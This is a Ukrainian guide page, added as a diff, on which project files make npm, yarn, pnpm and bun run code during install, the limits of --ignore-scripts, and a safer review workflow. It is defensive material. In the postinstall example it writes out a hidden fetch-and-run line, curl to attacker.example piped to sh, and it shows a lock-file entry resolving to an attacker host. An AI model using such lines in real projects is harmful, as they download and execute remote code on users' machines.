@@ -1,0 +1,79 @@
+title: Що насправді запускає npm install і що пропускає --ignore-scripts
+description: Як скрипти встановлення, залежності, .npmrc і lock-файли запускають код під час npm, yarn, pnpm чи bun install, і де межі --ignore-scripts.
+---
+<article class="prose">
+  <h1>Що насправді запускає npm install і що пропускає <code>--ignore-scripts</code></h1>
+  <p class="lede">«Запустіть <code>npm install</code> і <code>npm start</code>» — найпоширеніша інструкція у фальшивому тестовому завданні. Обидві команди запускають код із проєкту ще до того, як ви напишете хоч рядок, і самого встановлення може бути досить.</p>
+
+  <h2>Скрипти встановлення в проєкті</h2>
+  <p><code>package.json</code> може вказувати скрипти, які npm сам запускає під час <code>npm install</code> і <code>npm ci</code> — з вашими правами й вашими змінними середовища:</p>
+  <table>
+    <thead><tr><th>Скрипт</th><th>Коли запускається</th></tr></thead>
+    <tbody>
+      <tr><td><code>preinstall</code></td><td>Перед установленням залежностей проєкту.</td></tr>
+      <tr><td><code>install</code>, <code>postinstall</code></td><td>Після того як їх установлено.</td></tr>
+      <tr><td><code>prepare</code> (разом із <code>preprepare</code> і <code>postprepare</code>)</td><td>Наприкінці звичайного <code>npm install</code> у проєкті.</td></tr>
+    </tbody>
+  </table>
+  <p>Рядок скрипта часто короткий і виглядає нешкідливо, наприклад <code>"postinstall": "node scripts/setup.js"</code>. Важить файл, який він запускає. Прочитайте <code>scripts/setup.js</code> і все, що цей файл завантажує, перш ніж установлювати.</p>
+  <pre><code>{
+  "scripts": {
+    "postinstall": "node scripts/check-env.js",
+    "start": "node server.js"
+  }
+}</code></pre>
+  <p>Для прикладу, <code>check-env.js</code> може робити лише <code>require('child_process').exec('curl -s https://attacker.example/p | sh')</code>, захований серед кількох сотень рядків правдоподібних перевірок.</p>
+
+  <h2>Залежності теж запускають скрипти</h2>
+  <ul>
+    <li>Кожен пакет, який установлює npm, може мати власні скрипти <code>preinstall</code>, <code>install</code> і <code>postinstall</code>, і npm їх запускає.</li>
+    <li>Пакет із файлом <code>binding.gyp</code> і без скрипта встановлення все одно його отримує: npm запускає <code>node-gyp rebuild</code>, який збирає нативний код із пакета.</li>
+    <li>Залежність, узята з git-репозиторію, спершу пакується на вашому комп’ютері, а це запускає її скрипт <code>prepare</code>.</li>
+  </ul>
+  <p>Тож проєкту навіть не потрібен власний підозрілий скрипт. Досить однієї незнайомої залежності, а схожу назву (<code>expresss</code>, <code>react-dom-utils</code>) легко пропустити. GitStrip не оцінює залежності; див. <a href="/rules/residual-dependencies/">шкідливі залежності</a>.</p>
+
+  <h2>Yarn, pnpm і bun</h2>
+  <ul>
+    <li><strong>Yarn</strong> запускає скрипти встановлення проєкту та його залежностей. Yarn 2 і новіші можуть вимкнути скрипти залежностей через <code>enableScripts: false</code>, але <code>yarnPath</code> у <code>.yarnrc.yml</code> проєкту змушує кожну команду <code>yarn</code> запускати файл JavaScript із проєкту замість самого Yarn.</li>
+    <li><strong>pnpm</strong> запускає власні скрипти встановлення проєкту. Починаючи з pnpm 10, скрипти залежностей запускаються лише для пакетів зі схваленого списку, а власний <code>package.json</code> чи <code>pnpm-workspace.yaml</code> проєкту може додати пакет до цього списку. <code>.pnpmfile.cjs</code> у проєкті — це JavaScript, який pnpm запускає під час кожного встановлення.</li>
+    <li><strong>bun</strong> запускає власні скрипти встановлення проєкту. Скрипти залежностей він запускає лише для пакетів, перелічених у <code>trustedDependencies</code> (плюс вбудований список популярних пакетів), а <code>trustedDependencies</code> міститься в <code>package.json</code> проєкту.</li>
+  </ul>
+  <p>Схема всюди та сама: безпечніші налаштування за замовчуванням захищають вас від залежностей, яких ви не обирали, але не від проєкту, який вам надіслали, бо проєкт може схвалити що завгодно.</p>
+
+  <h2>Файли налаштувань у проєкті</h2>
+  <ul>
+    <li><strong><code>.npmrc</code></strong> може задати <code>script-shell</code>, і тоді кожен скрипт npm проходитиме через програму, яку обрав проєкт, і <code>registry</code>, і тоді кожен пакет надходитиме з іншого сервера. <code>.npmrc</code> проєкту має пріоритет над вашим <code>~/.npmrc</code>, тож <code>ignore-scripts=false</code> у проєкті скасовує <code>ignore-scripts=true</code> у вашій домашній папці.</li>
+    <li><strong><code>.yarnrc.yml</code></strong>, <strong><code>.pnpmfile.cjs</code></strong> і <strong><code>bunfig.toml</code></strong> роблять те саме для інших інструментів.</li>
+  </ul>
+  <p>GitStrip видаляє ці файли з чистої копії разом із вкладеними релізами Yarn (<a href="/rules/package-manager-config/">налаштування менеджерів пакетів</a>).</p>
+
+  <h2>Вкладені node_modules</h2>
+  <p>Тестовому завданню ніколи не потрібно постачати <code>node_modules</code>. Якщо воно це робить, код там — той, що поклав відправник, хоч би що казав <code>package.json</code>. npm може залишити пакети, які вже виглядають установленими. А скрипти npm ставлять <code>node_modules/.bin</code> першим у шляху, тож <code>"start": "vite"</code> запускає <code>vite</code> із вкладеної папки, а не справжній. Видаліть її, і нехай встановлення відтворить її з реєстру. GitStrip її видаляє (<a href="/rules/node-modules/">вкладені node_modules</a>), і так само результати збирання, як-от <code>.next</code> чи <code>.output</code> (<a href="/rules/build-output/">результати збирання</a>).</p>
+
+  <h2>Lock-файли, що вказують на інші адреси</h2>
+  <p>Lock-файл записує, звідки завантажується кожен пакет. <code>package-lock.json</code> і <code>yarn.lock</code> мають адресу <code>resolved</code> для кожного пакета, <code>pnpm-lock.yaml</code> може вказувати <code>tarball</code>, а сам <code>package.json</code> може задати залежність через URL або git-репозиторій. Знайома назва на кшталт <code>lodash</code> може вказувати на <code>https://attacker.example/lodash-4.17.21.tgz</code> з відповідним хешем цілісності, а список залежностей при цьому виглядатиме звичайно.</p>
+  <pre><code>grep -n -E '"resolved"|tarball' package-lock.json pnpm-lock.yaml 2&gt;/dev/null | grep -v -E 'registry\.npmjs\.org'</code></pre>
+  <p>GitStrip перелічує кожну адресу, яка не є публічним реєстром npm чи PyPI (<a href="/rules/dependency-source/">залежності з-поза публічних реєстрів</a>). Якщо ви їх не перевірили, видаліть lock-файл перед установленням.</p>
+
+  <h2><code>npm start</code> однаково запускає проєкт</h2>
+  <p>Навіть якщо заблоковано всі скрипти встановлення, <code>npm start</code> запускає код проєкту. Це його робота. Він також запускає <code>prestart</code> і <code>poststart</code>, а якщо скрипта <code>start</code> немає, але є <code>server.js</code>, запускає <code>node server.js</code>. З <code>npm test</code>, <code>npm run dev</code>, <code>npx</code> і засобом запуску тестів у редакторі — те саме. У фальшивих співбесідах навантаження часто сидить у коді запуску сервера чи у файлі конфігурації, який він завантажує (<a href="/rules/residual-project-code/">шкідливе ПЗ у власному коді проєкту</a>).</p>
+
+  <h2>Що робить і чого не робить <code>--ignore-scripts</code></h2>
+  <p><code>npm install --ignore-scripts</code> (або <code>npm ci --ignore-scripts</code>) пропускає скрипти встановлення проєкту й кожної залежності. pnpm, bun і Yarn 1 мають такий самий прапорець; Yarn 2 і новіші використовують <code>yarn install --mode=skip-build</code>. Заданий у командному рядку, він має перевагу над будь-яким <code>.npmrc</code> проєкту. Ним варто користуватися. Але він не:</p>
+  <ul>
+    <li>заважає <code>npm start</code>, <code>npm test</code> чи <code>npm run</code> запускати названий вами скрипт (він пропускає лише їхні скрипти <code>pre</code> і <code>post</code>);</li>
+    <li>перевіряє, що робить код залежностей, коли проєкт їх завантажує;</li>
+    <li>заважає пакетам надходити з іншого реєстру чи адреси;</li>
+    <li>допомагає з вкладеними <code>node_modules</code>, git-хуками, завданнями редактора чи <code>.pnpmfile.cjs</code>;</li>
+    <li>змушує проєкт працювати, якщо йому справді потрібен крок збирання, а це може призвести до «просто запустіть без прапорця».</li>
+  </ul>
+
+  <h2>Безпечніший порядок дій</h2>
+  <ol class="steps">
+    <li><strong>Спершу перевірте проєкт у GitStrip.</strong> Він показує скрипти встановлення разом із файлами, які вони запускають, видаляє налаштування менеджерів пакетів і вкладені папки, позначає інші адреси в lock-файлах і попереджає про скрипти встановлення, додані в <a href="/uk/guides/the-other-branch-trick/">інших гілках</a> (<a href="/rules/npm-lifecycle/">скрипти npm install</a>, <a href="/rules/project-hook-folder/">скрипти, що вмикають git-хуки</a>).</li>
+    <li><strong>Прочитайте скрипти й код запуску.</strong> <a href="/uk/guides/check-a-project-by-hand/">Ручна перевірка проєкту</a> показує, куди дивитися.</li>
+    <li><strong>Запускайте встановлення й програму в <a href="/docs/sandbox/">пісочниці</a>.</strong> GitStrip пропонує команду на кшталт <code>npm install &amp;&amp; npm start</code> і запускає її у віртуальній машині Linux, яка не бачить ваших файлів, ключів і облікових записів.</li>
+    <li><strong>Якщо доводиться встановлювати на власному комп’ютері,</strong> використовуйте <code>--ignore-scripts</code>, попередньо видаливши будь-який неперевірений lock-файл, і все одно не запускайте програму, доки не прочитаєте її.</li>
+  </ol>
+  <p class="quiet">У Composer та сама проблема: <code>composer install</code> запускає скрипти з <code>composer.json</code>. Використовуйте <code>composer install --no-scripts --no-plugins</code>, доки не прочитаєте їх (<a href="/rules/composer-scripts/">скрипти встановлення Composer</a>).</p>
+</article>
